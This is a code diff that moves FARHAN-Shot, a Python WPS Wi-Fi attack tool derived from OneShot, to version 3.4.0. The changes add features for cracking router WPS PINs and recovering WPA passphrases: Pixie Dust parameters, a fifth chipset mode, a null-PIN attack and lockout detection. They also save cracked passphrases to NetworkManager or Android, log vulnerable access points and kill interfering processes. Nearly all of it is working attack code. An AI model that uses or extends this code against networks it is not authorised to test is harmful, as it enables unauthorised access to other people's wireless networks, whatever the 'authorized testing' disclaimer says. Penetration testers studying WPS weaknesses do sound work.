@@ -1,10 +1,11 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-FARHAN-Shot v3.3.0 -- Advanced WPS Penetration Testing Framework
+FARHAN-Shot v3.4.0 -- Advanced WPS Penetration Testing Framework
 Author  : Gtajisan (FARHAN-MUH-TASIM)
 GitHub  : https://github.com/Gtajisan/FARHAN-Shot
 Based on: OneShot 0.0.2 (c) 2017 rofl0r
+OSE features from OneShot-Extended (c) chickendrop89
 License : MIT
 For authorized security testing only.
 """
@@ -70,7 +71,7 @@ FS_HIDE_PIN      = False
 FS_HIDE_PASSWORD = False
 FS_HIDE_MAC      = False
 
-__version__ = '3.3.0'
+__version__ = '3.4.0'
 
 # -- ANSI color definitions ------------------------------------------------------
 red = "\033[1;31m"
@@ -3474,7 +3475,7 @@ class PixiewpsData:
     """Container for WPS crypto material extracted from a Pixie Dust exchange."""
 
     __slots__ = ('pke', 'pkr', 'e_hash1', 'e_hash2', 'authkey',
-                 'e_nonce', 'r_nonce', 'e_s1', 'e_s2')
+                 'e_nonce', 'r_nonce', 'e_s1', 'e_s2', 'e_bssid')
 
     def __init__(self):
         self.pke      = ''
@@ -3486,6 +3487,7 @@ class PixiewpsData:
         self.r_nonce  = ''
         self.e_s1     = ''
         self.e_s2     = ''
+        self.e_bssid  = ''
 
     def clear(self):
         self.__init__()
@@ -3577,6 +3579,8 @@ class PixiewpsData:
             parts += ['--e-s1',    self.e_s1]
         if self.e_s2:
             parts += ['--e-s2',    self.e_s2]
+        if self.e_bssid:
+            parts += ['--e-bssid', self.e_bssid]
         # Attack modifiers
         if mode is not None:
             parts += ['--mode', str(mode)]
@@ -3635,7 +3639,7 @@ class ConnectionStatus:
     __slots__ = ('status', 'last_m_message', 'bssid', 'essid',
                  'wpa_psk', 'wps_locked', 'lock_wait', 'm_message_time',
                  'attempt_start_time', 'auth_failures',
-                 '_last_printed', '_scan_cycles')
+                 '_last_printed', '_scan_cycles', 'del_station_count')
 
     def __init__(self):
         self.status            = ''
@@ -3650,6 +3654,7 @@ class ConnectionStatus:
         self.auth_failures     = 0     # consecutive authentication failures
         self._last_printed     = ''    # dedup: last message category printed
         self._scan_cycles      = 0     # count of scan→assoc→assoc'd cycles this attempt
+        self.del_station_count = 0     # NL80211_CMD_DEL_STATION occurrences (de-auth events)
 
     def isFirstHalfValid(self) -> bool:
         return self.last_m_message > 5
@@ -3782,6 +3787,9 @@ class Companion:
         self.generator      = WPSpin()
         self._current_bssid = ''
 
+        self._vuln_list_file = self.advanced_options.get('vuln_list_file', None)
+        self._save_ap        = self.advanced_options.get('save_ap', False)
+
         atexit.register(self.cleanup)
 
     def __init_wpa_supplicant(self):
@@ -3895,6 +3903,12 @@ class Companion:
                 else:
                     print(f'{info} Received WSC NACK')
                     print(f'{err} Wrong PIN')
+            elif 'Received M2D' in line:
+                # M2D means the AP rejected enrollment (device password ID mismatch,
+                # admin lockout, or WPS 2.0 restricted mode).
+                self.connection_status.status = 'WPS_FAIL'
+                print(f'{err} Received WPS M2D -- AP denied enrollment '
+                      f'(AP may be admin-locked, WPS-disabled, or in WPS 2.0 restricted mode)')
             elif 'Enrollee Nonce' in line and 'hexdump' in line:
                 val = get_hex(line)
                 if len(val) == 16 * 2:
@@ -4087,6 +4101,12 @@ class Companion:
                 else:
                     print(ok + ' Associated: {}'.format(bssid))
             self.connection_status._last_printed = _assoc_key
+        elif 'NL80211_CMD_DEL_STATION' in line:
+            self.connection_status.del_station_count += 1
+            if self.connection_status.del_station_count == 5:
+                print(f'\n{warn} AP has sent {self.connection_status.del_station_count} '
+                      f'de-authentication events (NL80211_CMD_DEL_STATION) -- '
+                      f'rate-limiting or WPS lockout likely')
         elif 'EAPOL: txStart' in line:
             self.connection_status.status = 'eapol_start'
             # If we suppressed cycles with \r, print a newline first to close that line
@@ -4106,6 +4126,7 @@ class Companion:
 
     def __runPixiewps(self, showcmd=False, full_range=False):
         print(f"\n{info} Running Pixiewps...")
+        self.pixie_creds.e_bssid = self._current_bssid
         print(self.pixie_creds.summary())
 
         def _run_pixiewps(cmd, label='auto'):
@@ -4212,6 +4233,7 @@ class Companion:
             2: 'Broadcom',
             3: 'Realtek/Ralink-2',
             4: 'Atheros/Qualcomm',
+            5: 'D-Link/Realtek-v2',
         }
         chipset_hint = _chipset_mode_hint(self._current_bssid)
         if chipset_hint:
@@ -4219,7 +4241,7 @@ class Companion:
             print(f'{info} OUI -> suspected {lbl} chipset -- trying mode {chipset_hint} first')
             _ordered_modes = (
                 [(chipset_hint, lbl)] +
-                [(m, _MLABELS[m]) for m in (3, 1, 2, 4) if m != chipset_hint]
+                [(m, _MLABELS[m]) for m in (3, 1, 2, 4, 5) if m != chipset_hint]
             )
         else:
             _ordered_modes = [
@@ -4227,6 +4249,7 @@ class Companion:
                 (1, 'Ralink/MediaTek'),
                 (2, 'Broadcom'),
                 (4, 'Atheros/Qualcomm'),
+                (5, 'D-Link/Realtek-v2'),
             ]
 
         for mode, label in _ordered_modes:
@@ -4471,6 +4494,10 @@ class Companion:
                       f'AP may be unreachable or rate-limiting.')
                 self.connection_status.status = 'WPS_FAIL'
                 break
+            if not os.path.exists(f'/sys/class/net/{self.interface}'):
+                print(f'\n{err} Interface {self.interface} disappeared during WPS exchange -- aborting')
+                self.connection_status.status = 'WPS_FAIL'
+                break
             ready, _, _ = _select.select([self.wpas.stdout], [], [], 0.1)
             if not ready:
                 continue
@@ -4557,6 +4584,11 @@ class Companion:
             if self.save_result:
                 self.__saveResult(bssid, self.connection_status.essid,
                                   pin, self.connection_status.wpa_psk)
+            if self._save_ap and not pbc_mode:
+                _sa_essid = self.connection_status.essid
+                _sa_psk   = self.connection_status.wpa_psk
+                if _sa_essid and _sa_psk:
+                    NetworkManager.save_ap(_sa_essid, _sa_psk, is_android=isAndroid())
             if not pbc_mode:
                 filename = self.pixiewps_dir + '{}.run'.format(bssid.replace(':', '').upper())
                 try:
@@ -4580,9 +4612,24 @@ class Companion:
             if self.pixie_creds.partial_ok():
                 pixiedust_pin = self.__runPixiewps(showpixiecmd, pixieforce)
                 if pixiedust_pin:
-                    return self.single_connection(bssid, pin=pixiedust_pin, pixiemode=False,
-                                                  store_pin_on_fail=True, output_file=output_file,
-                                                  freq_mhz=freq_mhz)
+                    _px_result = self.single_connection(
+                        bssid, pin=pixiedust_pin, pixiemode=False,
+                        store_pin_on_fail=True, output_file=output_file,
+                        freq_mhz=freq_mhz)
+                    if _px_result:
+                        if self._vuln_list_file:
+                            _add_to_vuln_list(
+                                self._vuln_list_file,
+                                _get_vendor(bssid) or '',
+                                bssid,
+                                _px_result.get('essid', '') if isinstance(_px_result, dict) else '')
+                        if self._save_ap and isinstance(_px_result, dict):
+                            _s_essid = _px_result.get('essid', '')
+                            _s_psk   = _px_result.get('wpa_psk', '')
+                            if _s_essid and _s_psk:
+                                NetworkManager.save_ap(_s_essid, _s_psk,
+                                                       is_android=isAndroid())
+                    return _px_result
 
                 # ── Smart auto-fallback after Pixie Dust fails ───────────────
                 # Build a confidence-ordered vendor PIN list using WPSVulnEngine
@@ -5871,6 +5918,48 @@ class NetworkManager:
             print(f'{err} Failed to connect to {ssid}: {e}')
             return False
 
+    @staticmethod
+    def save_ap(essid, password, is_android=False):
+        """Persist a cracked AP to NetworkManager (Linux) or Android WiFi (Android).
+
+        Linux  : nmcli connection add type wifi con-name <essid> ssid <essid>
+                 wifi-sec.key-mgmt wpa-psk wifi-sec.psk <password>
+        Android: cmd -w wifi connect-network <essid> wpa2 <password>
+        """
+        if is_android:
+            try:
+                r = subprocess.run(
+                    ['cmd', '-w', 'wifi', 'connect-network', essid, 'wpa2', password],
+                    capture_output=True, text=True, timeout=10
+                )
+                if r.returncode == 0:
+                    print(f'{ok} AP saved to Android WiFi manager: {essid}')
+                    return True
+                print(f'{warn} Android connect-network failed: {r.stderr.strip() or r.stdout.strip()}')
+            except Exception as e:
+                print(f'{warn} Android save-AP error: {e}')
+            return False
+
+        if not NetworkManager.is_available():
+            print(f'{warn} nmcli not available -- cannot save AP to NetworkManager')
+            return False
+        try:
+            r = subprocess.run(
+                ['nmcli', 'connection', 'add', 'type', 'wifi',
+                 'con-name', essid, 'ssid', essid,
+                 'wifi-sec.key-mgmt', 'wpa-psk',
+                 'wifi-sec.psk', password],
+                capture_output=True, text=True, timeout=10
+            )
+            if r.returncode == 0:
+                print(f'{ok} AP credentials saved to NetworkManager: {essid}')
+                return True
+            print(f'{warn} nmcli save-AP failed: {r.stderr.strip() or r.stdout.strip()}')
+            return False
+        except Exception as e:
+            print(f'{warn} NetworkManager.save_ap error: {e}')
+            return False
+
 
 class OnlineBruteforcer:
     """Threaded online WPS PIN bruteforcer."""
@@ -6504,6 +6593,138 @@ def ifaceUp(iface, down=False):
     return res.returncode == 0
 
 
+def _add_to_vuln_list(vuln_list_file: str, device_model: str, bssid: str, essid: str = '') -> None:
+    """Append a successfully Pixie-Dusted device to vulnwsc.txt.
+
+    Skips the entry silently if the BSSID is already present in the file.
+    Format matches OneShot / FARHAN-Shot convention:
+        <Model> (<BSSID>) [<ESSID>] (Pixie Dust, <timestamp>)
+    """
+    if not vuln_list_file:
+        return
+    try:
+        if os.path.isfile(vuln_list_file):
+            with open(vuln_list_file, 'r', encoding='utf-8', errors='replace') as _f:
+                if bssid.upper() in _f.read():
+                    return
+        parts = []
+        if device_model:
+            parts.append(device_model)
+        parts.append(f'({bssid})')
+        if essid:
+            parts.append(f'[{essid}]')
+        ts    = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
+        entry = ' '.join(parts) + f' (Pixie Dust, {ts})\n'
+        with open(vuln_list_file, 'a', encoding='utf-8') as _f:
+            _f.write(entry)
+        print(f'{ok} Added to vulnerability list: {" ".join(parts)}')
+    except Exception as _e:
+        print(f'{warn} Could not update vulnerability list: {_e}')
+
+
+def _get_interfering_processes() -> dict:
+    """Return a mapping of {pid: cmdline} for processes that hold netlink sockets.
+
+    These processes (e.g. NetworkManager, wpa_supplicant instances) can
+    conflict with FARHAN-Shot's wpa_supplicant.  Uses /proc/net/netlink to
+    enumerate active netlink socket inodes, then walks /proc/*/fd/ to find
+    which running processes own them.
+    """
+    interfering: dict = {}
+    try:
+        with open('/proc/net/netlink', 'r') as _f:
+            _lines = _f.readlines()[1:]
+        netlink_inodes: set = set()
+        for _ln in _lines:
+            _parts = _ln.split()
+            if len(_parts) >= 10:
+                netlink_inodes.add(_parts[9])
+        if not netlink_inodes:
+            return interfering
+        for _pid_dir in os.listdir('/proc'):
+            if not _pid_dir.isdigit():
+                continue
+            _pid = int(_pid_dir)
+            try:
+                _fd_dir = f'/proc/{_pid}/fd'
+                for _fd in os.listdir(_fd_dir):
+                    try:
+                        _link = os.readlink(f'{_fd_dir}/{_fd}')
+                        if _link.startswith('socket:['):
+                            _inode = _link[8:-1]
+                            if _inode in netlink_inodes:
+                                with open(f'/proc/{_pid}/cmdline', 'rb') as _cf:
+                                    _cmd = _cf.read().decode('utf-8', errors='replace').replace('\x00', ' ').strip()
+                                _exe = _cmd.split()[0] if _cmd else ''
+                                if _cmd and 'FARHAN' not in _cmd and 'farhan' not in _cmd:
+                                    if 'wpa_supplicant' in _cmd or 'NetworkManager' in _cmd \
+                                            or 'dhclient' in _cmd or 'dhcpcd' in _cmd \
+                                            or 'connman' in _cmd or 'iwd' in _cmd:
+                                        interfering[_pid] = _cmd
+                                        break
+                    except (PermissionError, FileNotFoundError, OSError):
+                        pass
+            except (PermissionError, FileNotFoundError, OSError):
+                pass
+    except Exception:
+        pass
+    return interfering
+
+
+_KILLED_PROCS_FILE = '/tmp/.farhan_shot_killed.json'
+
+
+def _kill_interfering_processes() -> dict:
+    """Kill processes that may interfere with wpa_supplicant.
+
+    Detected via netlink socket ownership (see _get_interfering_processes).
+    Their command lines are saved to _KILLED_PROCS_FILE for later restoration.
+    Returns the {pid: cmdline} dict of killed processes.
+    """
+    procs = _get_interfering_processes()
+    if not procs:
+        print(f'{info} No interfering processes detected')
+        return {}
+    killed: dict = {}
+    for _pid, _cmd in procs.items():
+        try:
+            os.kill(_pid, _signal.SIGTERM)
+            killed[str(_pid)] = _cmd
+            _name = _cmd.split()[0] if _cmd else str(_pid)
+            print(f'{ok} Stopped interfering process [{_pid}]: {_name}')
+        except (ProcessLookupError, PermissionError) as _e:
+            print(f'{warn} Could not stop PID {_pid}: {_e}')
+    if killed:
+        try:
+            with open(_KILLED_PROCS_FILE, 'w') as _jf:
+                json.dump(killed, _jf)
+        except Exception as _e:
+            print(f'{warn} Could not save killed-process list: {_e}')
+    return killed
+
+
+def _restore_killed_processes() -> None:
+    """Re-launch processes previously stopped by _kill_interfering_processes."""
+    try:
+        with open(_KILLED_PROCS_FILE, 'r') as _jf:
+            killed = json.load(_jf)
+    except (FileNotFoundError, json.JSONDecodeError):
+        return
+    for _pid_str, _cmd in killed.items():
+        _parts = [p for p in _cmd.split() if p]
+        if not _parts:
+            continue
+        try:
+            subprocess.Popen(_parts, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            print(f'{ok} Restored process: {_parts[0]}')
+        except Exception as _e:
+            print(f'{warn} Could not restore process ({_parts[0]}): {_e}')
+    try:
+        os.remove(_KILLED_PROCS_FILE)
+    except Exception:
+        pass
+
+
 def die(msg):
     sys.stderr.write(f'{red}[!]{reset} {msg}\n')
     sys.exit(1)
@@ -6511,8 +6732,9 @@ def die(msg):
 
 def usage():
     return """
-FARHAN-Shot v3.3.0 -- Advanced WPS Penetration Testing Tool
+FARHAN-Shot v3.4.0 -- Advanced WPS Penetration Testing Framework
 Based on OneShot 0.0.2 (c) 2017 rofl0r | Enhanced by Gtajisan
+OSE features integrated from OneShot-Extended by chickendrop89
 
 %(prog)s <arguments>
 
@@ -6524,6 +6746,7 @@ Attack modes:
     -K, --pixie-dust         : Pixie Dust attack (offline PIN crack)
     -B, --bruteforce         : Online WPS PIN bruteforce (Reaver-style)
     --pbc                    : WPS push-button connect
+    -N, --null-pin           : Try null PIN (00000000) against the target AP
 
 Target:
     -b, --bssid=<mac>        : Target AP BSSID (skip scan)
@@ -6548,6 +6771,7 @@ Output:
     -w, --write              : Save credentials to reports/stored.{txt,csv}
     -o, --output=<file.json> : Export cracked credentials to JSON file
     --no-color               : Disable colored output (useful for logging)
+    --save-ap                : Save cracked AP to NetworkManager (or Android WiFi) on success
 
 Advanced:
     -d, --delay=<n>          : Delay between PIN attempts in seconds [0]
@@ -6574,6 +6798,9 @@ Advanced:
     --detect-weak-algo       : Analyse target for weak PIN algorithms before attack
     --bypass-rate-limit      : Enable rate-limit bypass strategies (progressive delay)
     --wordlist=<file>        : Run dictionary attack from a wordlist file
+    -k, --kill               : Kill interfering processes (NM, dhclient, etc.) before attack
+    --restore-procs          : Restore processes killed by -k/--kill on exit
+    -D, --dont-touch-settings: (Android) Do not disable/restore WiFi on start/exit
 
 Output files (written automatically on crack success):
     Wifi.txt                 : Credentials in script directory (fallback: ~/Wifi.txt)
@@ -6585,6 +6812,9 @@ Example:
     %(prog)s -i wlan0 -K                                  # Pixie Dust on all APs
     %(prog)s -i wlan0 -b AA:BB:CC:DD:EE:FF -K            # Pixie Dust on specific AP
     %(prog)s -i wlan0 -B -d 1                             # Bruteforce with 1s delay
+    %(prog)s -i wlan0 -K -N                               # Pixie Dust then null-PIN
+    %(prog)s -i wlan0 -k --restore-procs -K               # Kill NM, attack, restore NM
+    %(prog)s -i wlan0 -K --save-ap                        # Crack & save AP to NetworkManager
     %(prog)s -i wlan0 --scan-only                         # Scan and show APs
     %(prog)s -i wlan0 --scan-only --min-rssi -70          # Only show nearby networks
     %(prog)s -i wlan0 --scan-only --prefer-close          # Sort by signal strength
@@ -6731,6 +6961,18 @@ if __name__ == '__main__':
     parser.add_argument('--plan',                   action='store_true',
                         help='Show the confidence-ordered attack plan for the target BSSID, then exit')
 
+    # -- OSE-integrated options (OneShot-Extended) --------------------------------
+    parser.add_argument('-N', '--null-pin',         action='store_true',
+                        help='Try null PIN (00000000) against the target AP')
+    parser.add_argument('-k', '--kill',             action='store_true',
+                        help='Kill interfering wireless processes (NetworkManager, dhclient, etc.) before attack')
+    parser.add_argument('--restore-procs',          action='store_true',
+                        help='Restore processes killed by -k/--kill when the tool exits')
+    parser.add_argument('--save-ap',                action='store_true',
+                        help='Save cracked AP credentials to NetworkManager (Linux) or Android WiFi on success')
+    parser.add_argument('-D', '--dont-touch-settings', action='store_true',
+                        help='(Android) Do not disable WiFi on start or restore it on exit')
+
     args = parser.parse_args()
 
     # Apply --no-color globally and strip indicators down to plain ASCII
@@ -6845,7 +7087,11 @@ if __name__ == '__main__':
         except (IndexError, ValueError):
             print(f'{warn} Invalid --recurring-delay format. Expected n:s (e.g. 10:5)')
 
-    # -- Build advanced_options dict for Companion --------------------------------
+    # -- Apply --null-pin: override pin to 00000000 before any attack starts -------
+    if getattr(args, 'null_pin', False):
+        print(f'{info} --null-pin: using PIN 00000000 (null-pin attack)')
+        args.pin = '00000000'
+
     _advanced_options = {
         'delay':            args.delay or 0,
         'timeout':          args.timeout,
@@ -6858,12 +7104,21 @@ if __name__ == '__main__':
         'mac_changer':      getattr(args, 'mac_changer', False),
         'session':          getattr(args, 'session', None),
         'recurring_delay':  _recurring_delay_parsed,
+        'vuln_list_file':   args.vuln_list,
+        'save_ap':          getattr(args, 'save_ap', False),
     }
 
     # -- Optional pre-attack steps ------------------------------------------------
     if getattr(args, 'handle_rfkill', False):
         print(f'{info} Attempting to unblock RF-Kill...')
         RFKill.disable_rfkill(args.interface)
+
+    if getattr(args, 'kill', False):
+        print(f'{info} Killing interfering wireless processes...')
+        _kill_interfering_processes()
+        if getattr(args, 'restore_procs', False):
+            atexit.register(_restore_killed_processes)
+            print(f'{info} Killed processes will be restored on exit (--restore-procs)')
 
     if getattr(args, 'use_nm', False):
         if NetworkManager.is_available():
@@ -6895,10 +7150,11 @@ if __name__ == '__main__':
         sys.exit(0)
 
     # -- Main attack loop ---------------------------------------------------------
+    _dont_touch = getattr(args, 'dont_touch_settings', False)
     while True:
         android_network = AndroidNetwork()
         try:
-            if isAndroid():
+            if isAndroid() and not _dont_touch:
                 android_network.storeAlwaysScanState()
                 android_network.disableWifi()
 
@@ -7075,7 +7331,7 @@ if __name__ == '__main__':
                 print(f"\n{info} Aborted.")
                 break
         finally:
-            if isAndroid():
+            if isAndroid() and not _dont_touch:
                 android_network.enableWifi()
 
     if args.iface_down:
